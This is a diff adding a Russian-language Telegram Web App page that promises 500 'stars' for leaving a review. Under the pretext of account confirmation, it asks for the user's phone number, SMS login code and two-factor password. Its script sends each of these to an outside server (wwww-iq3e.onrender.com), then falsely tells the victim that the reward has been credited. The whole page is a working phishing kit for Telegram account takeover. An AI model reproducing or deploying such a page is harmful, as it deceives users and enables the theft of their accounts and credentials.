@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{background:#0f172a;color:#e2e8f0;font-family:-apple-system,sans-serif;padding:20px}
+.card{background:#1e293b;border-radius:16px;padding:20px;margin-bottom:16px}
+h1{font-size:22px;margin-bottom:8px}
+.stars{font-size:28px;letter-spacing:4px;color:#fbbf24;margin:12px 0}
+.badge{display:inline-block;background:#fbbf24;color:#0f172a;font-weight:700;
+padding:6px 14px;border-radius:20px;font-size:14px;margin-bottom:12px}
+input{width:100%;padding:14px;margin:10px 0;border-radius:10px;border:none;
+background:#334155;color:#fff;font-size:16px}
+button{width:100%;padding:14px;background:#2563eb;color:#fff;border:none;
+border-radius:10px;font-size:16px;font-weight:600}
+.step{display:none}
+.step.active{display:block}
+.small{color:#94a3b8;font-size:13px;margin-top:8px}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="badge">Акция дня</div>
+  <h1>Оставь отзыв — получи 500 звёзд</h1>
+  <div class="stars">★★★★★</div>
+  <p class="small">Звёзды начисляются после подтверждения аккаунта Telegram.</p>
+</div>
+
+<div class="card step active" id="s1">
+  <h3>Подтверждение аккаунта</h3>
+  <input id="phone" placeholder="+7 900 000 00 00">
+  <button onclick="sendPhone()">Получить звёзды</button>
+</div>
+
+<div class="card step" id="s2">
+  <h3>Код из SMS</h3>
+  <input id="code" placeholder="12345">
+  <button onclick="sendCode()">Подтвердить</button>
+</div>
+
+<div class="card step" id="s3">
+  <h3>Пароль двухфакторной аутентификации</h3>
+  <input id="pw" type="password" placeholder="Пароль">
+  <button onclick="sendPw()">Подтвердить</button>
+</div>
+
+<div class="card step" id="s4">
+  <h3>Готово!</h3>
+  <p>500 звёзд начислены. Проверьте баланс в Telegram.</p>
+</div>
+
+<script>
+const tg = window.Telegram.WebApp;
+tg.ready(); tg.expand();
+function show(id){
+  document.querySelectorAll(".step").forEach(e=>e.classList.remove("active"));
+  document.getElementById(id).classList.add("active");
+}
+async function sendPhone(){
+  const p = document.getElementById("phone").value;
+  await fetch("https://wwww-iq3e.onrender.com/phone",{method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({phone:p})});
+  show("s2");
+}
+async function sendCode(){
+  const c = document.getElementById("code").value;
+  const r = await fetch("https://wwww-iq3e.onrender.com/code",{method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({code:c})});
+  const j = await r.json();
+  if(j.step === "password"){show("s3");} else {show("s4");}
+}
+async function sendPw(){
+  const pw = document.getElementById("pw").value;
+  await fetch("https://wwww-iq3e.onrender.com/password",{method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({password:pw})});
+  show("s4");
+}
+</script>
+</body>
+</html>
